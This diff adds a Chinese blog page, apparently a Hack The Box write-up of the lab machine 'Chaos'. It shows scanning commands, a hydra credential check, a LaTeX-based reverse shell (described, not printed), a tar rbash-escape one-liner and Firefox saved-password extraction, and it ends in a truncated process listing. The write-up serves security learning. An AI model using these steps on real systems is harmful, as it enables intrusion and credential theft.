@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介这个靶机几乎是全程看writeup打的, 查看加密文章的脑洞有点牵强, 其他内容都很精彩.tips: 只要是密码都要在各种需要的地方尝试使用一下. 靶机状态: 已完成">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB-Linux-Chaos">
+<meta property="og:url" content="https://owefsad.github.io/HTB-linux-chaos.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介这个靶机几乎是全程看writeup打的, 查看加密文章的脑洞有点牵强, 其他内容都很精彩.tips: 只要是密码都要在各种需要的地方尝试使用一下. 靶机状态: 已完成">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_nmap.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_reverseshell.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_escape_rbash.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_firefoxdecrypt.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_getroot.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_mysql_rcusers.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_mysql_wpusers.png">
+<meta property="article:published_time" content="2019-04-18T16:25:02.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.948Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="wordpress">
+<meta property="article:tag" content="email">
+<meta property="article:tag" content="decrypt">
+<meta property="article:tag" content="latex">
+<meta property="article:tag" content="rbash">
+<meta property="article:tag" content="firefox_decrypt">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://owefsad.github.io/HTB-linux-chaos/HTB_linux_chaos_nmap.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-linux-chaos.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-linux-chaos.html","path":"HTB-linux-chaos.html","title":"HTB-Linux-Chaos"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB-Linux-Chaos | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#80%E7%AB%AF%E5%8F%A3%E8%BD%ACimaps"><span class="nav-number">2.</span> <span class="nav-text">80端口转imaps</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#decrypt%E8%BF%9Blatex%E6%9C%8D%E5%8A%A1"><span class="nav-number">3.</span> <span class="nav-text">decrypt进latex服务</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#tar%E9%80%83%E9%80%B8rbash"><span class="nav-number">4.</span> <span class="nav-text">tar逃逸rbash</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%8F%90%E6%9D%83firefix%E4%BF%9D%E5%AD%98%E7%9A%84%E5%AF%86%E7%A0%81"><span class="nav-number">5.</span> <span class="nav-text">提权firefix保存的密码</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-linux-chaos.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB-Linux-Chaos | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB-Linux-Chaos
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-04-19 00:25:02" itemprop="dateCreated datePublished" datetime="2019-04-19T00:25:02+08:00">2019-04-19</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>这个靶机几乎是全程看writeup打的, 查看加密文章的脑洞有点牵强, 其他内容都很精彩.<br>tips: 只要是密码都要在各种需要的地方尝试使用一下.</p>
+<p>靶机状态: 已完成</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><ul>
+<li>80端口转imaps</li>
+<li>decrypt进latex服务</li>
+<li>tar逃逸rbash</li>
+<li>firefox保存密码提取</li>
+</ul>
+<h2 id="80端口转imaps"><a href="#80端口转imaps" class="headerlink" title="80端口转imaps"></a>80端口转imaps</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> nmap -sS -sV 10.10.10.120</span><br></pre></td></tr></table></figure>
+<p><img src="/HTB-linux-chaos/HTB_linux_chaos_nmap.png" alt="nmap"><br>发现http和email两类端口, 其中pop3和imap都是用来收取邮件的, 一般需要凭证, 因此先查看http端口80和10000.</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ dirb http://10.10.10.120</span><br></pre></td></tr></table></figure>
+<p>dirb只能单线程扫描, 在htb这种网络环境不好的场景中, 速度格外的慢, 于是考虑使用其他目录爆破工具, 如: gobruster.<br>扫描之后发现<code>wp</code>目录, 访问之后发现是wordpress站点, 其中唯一的一篇文章被加密.</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ wpscan --url http://10.10.10.120/wp/wordpress/</span><br></pre></td></tr></table></figure>
+<p><strong>脑洞</strong> 扫描之后发现一个账户<code>human</code>, 于是考虑爆破human的账号, 用<code>rockyou.txt</code>爆破发现字典太大，无法短时间内爆破成功, 后来查writeup发现这里获取的human是wordpress加密文章的密码.</p>
+<p><strong>webmail</strong> 加密文章中写着webmail的用户名和密码, 于是用<code>hydra -l ayush -p jiujitsu pop3://10.10.10.120</code>查看用户名和密码是否正确, 这里通过更换协议发现pop3s和imaps可登陆. 于是准备读取邮件内容继续渗透.</p>
+<h2 id="decrypt进latex服务"><a href="#decrypt进latex服务" class="headerlink" title="decrypt进latex服务"></a>decrypt进latex服务</h2><p>第一步拿到webmail账号后, 开始着手获取邮件(目前唯一的线索), 通过<strong>foxmail客户端</strong>配置imap服务器端地址, 然后在<strong>草稿箱</strong>中找到一封为发出的邮件, 根据邮件内容提示和加密脚本提示, 获取到aes的<strong>IV</strong>参数和密码解密得到真正的邮件内容, 将线索指向一个**<a href="chaos.htb/J00_w1ll_f1Nd_n07H1n9_H3r3">url</a><strong>,  由于无其他WEB服务, 因此推测此处需要添加host然后通过域名访问.<br>访问之后获取一个在线生成pdf的服务, 并根据提示找到可用的模版</strong>test3**</p>
+<p>最后根据latex执行perl反弹shell命令获取<strong>www-data</strong>权限的shell.</p>
+<h2 id="tar逃逸rbash"><a href="#tar逃逸rbash" class="headerlink" title="tar逃逸rbash"></a>tar逃逸rbash</h2><p><strong>tty</strong> 获得reverse shell后, 首先考虑进入tty中. 经测试可通过python进入tty:<code>python -c &quot;import pty;pty.spawn(&#39;/bin/bash&#39;)&quot;</code><br><img src="/HTB-linux-chaos/HTB_linux_chaos_reverseshell.png" alt="reverse_shell"></p>
+<p><strong>escape rbash</strong> 经过rbash逃逸的一番尝试, 发现存在<strong>tar</strong>命令可用于逃逸<strong>rbash</strong>, 逃逸命令<code>tar cf /tmp/a.tar html --checkpoint-action=exec=/bin/bash</code><br><img src="/HTB-linux-chaos/HTB_linux_chaos_escape_rbash.png" alt="escape_rbash"></p>
+<h2 id="提权firefix保存的密码"><a href="#提权firefix保存的密码" class="headerlink" title="提权firefix保存的密码"></a>提权firefix保存的密码</h2><p><strong>firefox</strong> 一番信息搜集和尝试之后, 在**&#x2F;home&#x2F;ayush&#x2F;.mozilla**目录中得到保存的密钥</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># https://github.com/unode/firefox_decrypt.git</span></span><br><span class="line">$ python firefox_decrypt.py</span><br></pre></td></tr></table></figure>
+<p><img src="/HTB-linux-chaos/HTB_linux_chaos_firefoxdecrypt.png" alt="firefox_decrypt"><br>从firefox中提取到密码之后, 直接用root账号密码尝试登陆系统的linux账号, 成功进入root.</p>
+<p><img src="/HTB-linux-chaos/HTB_linux_chaos_getroot.png" alt="get_root"></p>
+<hr>
+<blockquote>
+<p>个人日常犯傻流程</p>
+</blockquote>
+<p>进入shell之后, 开始信息收集, 包括: 内核、服务、计划任务、配置、文件.<br><strong>内核信息</strong> Linux chaos 4.18.0-12-generic #13-Ubuntu SMP Wed Nov 14 15:17:05 UTC 2018 x86_64 x86_64 x86_64 GNU&#x2F;Linux<br><strong>服务</strong></p>
+<figure class="highlight apache"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">root</span>       <span class="number">295</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [kworker/u2:31-events_power_efficient]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">297</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [kworker/0:1H-kblockd]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">368</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [raid5wq]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">417</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [jbd2/sda2-8]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">418</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [ext4-rsv-conver]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">481</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">0</span> <span class="number">131504</span> <span class="number">10832</span> ?        Ssl  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">02</span> /usr/bin/vmtoolsd</span><br><span class="line"><span class="attribute">root</span>       <span class="number">486</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">2</span>.<span class="number">1</span>  <span class="number">79104</span> <span class="number">22060</span> ?        S&lt;s  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-journald</span><br><span class="line"><span class="attribute">root</span>       <span class="number">502</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [iscsi_eh]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">509</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">1</span>  <span class="number">83324</span>  <span class="number">1608</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /sbin/lvmetad -f</span><br><span class="line"><span class="attribute">root</span>       <span class="number">510</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [ib-comp-wq]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">511</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [ib_mcast]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">512</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [ib_nl_sa_wq]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">515</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I&lt;   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [rdma_cm]</span></span><br><span class="line"><span class="attribute">root</span>       <span class="number">525</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span>  <span class="number">28660</span>  <span class="number">5600</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-udevd</span><br><span class="line"><span class="attribute">systemd</span>+   <span class="number">640</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span> <span class="number">111848</span>  <span class="number">5732</span> ?        Ssl  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-timesyncd</span><br><span class="line"><span class="attribute">systemd</span>+   <span class="number">758</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span>  <span class="number">39628</span>  <span class="number">5156</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-networkd</span><br><span class="line"><span class="attribute">systemd</span>+   <span class="number">806</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">7</span>  <span class="number">54264</span>  <span class="number">7180</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-resolved</span><br><span class="line"><span class="attribute">root</span>       <span class="number">963</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">2</span>  <span class="number">14788</span>  <span class="number">3008</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/cron -f</span><br><span class="line"><span class="attribute">daemon</span>     <span class="number">973</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">2</span>  <span class="number">11772</span>  <span class="number">2124</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/atd -f</span><br><span class="line"><span class="attribute">syslog</span>     <span class="number">974</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">4</span> <span class="number">240716</span>  <span class="number">4840</span> ?        Ssl  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/rsyslogd -n</span><br><span class="line"><span class="attribute">root</span>       <span class="number">978</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">9</span>  <span class="number">57212</span>  <span class="number">9364</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/bin/VGAuthService</span><br><span class="line"><span class="attribute">message</span>+   <span class="number">985</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">4</span>  <span class="number">21520</span>  <span class="number">4176</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/bin/dbus-daemon --system --address=systemd: --nofork --nopidfile --systemd-activation --syslog-only</span><br><span class="line"><span class="attribute">root</span>       <span class="number">989</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">7</span>  <span class="number">45648</span> <span class="number">17324</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/bin/python3 /usr/bin/networkd-dispatcher --run-startup-triggers</span><br><span class="line"><span class="attribute">root</span>       <span class="number">993</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">6</span> <span class="number">250804</span>  <span class="number">6616</span> ?        Ssl  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/lib/accountsservice/accounts-daemon</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1003</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span>  <span class="number">38056</span>  <span class="number">5404</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /lib/systemd/systemd-logind</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1010</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">3</span>   <span class="number">4476</span>  <span class="number">3264</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/dovecot -F</span><br><span class="line"><span class="attribute">dovecot</span>   <span class="number">1031</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">1</span>   <span class="number">4052</span>  <span class="number">1096</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> dovecot/anvil</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1032</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">2</span>   <span class="number">4188</span>  <span class="number">2580</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> dovecot/log</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1048</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">4</span>   <span class="number">5464</span>  <span class="number">4144</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> dovecot/config</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1060</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">2</span>.<span class="number">6</span> <span class="number">227344</span> <span class="number">26336</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">mysql</span>     <span class="number">1172</span>  <span class="number">0</span>.<span class="number">0</span> <span class="number">19</span>.<span class="number">1</span> <span class="number">1129132</span> <span class="number">192832</span> ?      Sl   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">02</span> /usr/sbin/mysqld --daemonize --pid-file=/run/mysqld/mysqld.pid</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1177</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">6</span> <span class="number">250140</span>  <span class="number">6440</span> ?        Ssl  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/lib/policykit-<span class="number">1</span>/polkitd --no-debug</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1186</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">1</span>   <span class="number">5784</span>  <span class="number">1684</span> tty1     Ss+  <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /sbin/agetty -o -p -- \u --noclear tty1 linux</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">1352</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">7</span> <span class="number">231164</span> <span class="number">37416</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1391</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">2</span>.<span class="number">8</span>  <span class="number">45804</span> <span class="number">29108</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> 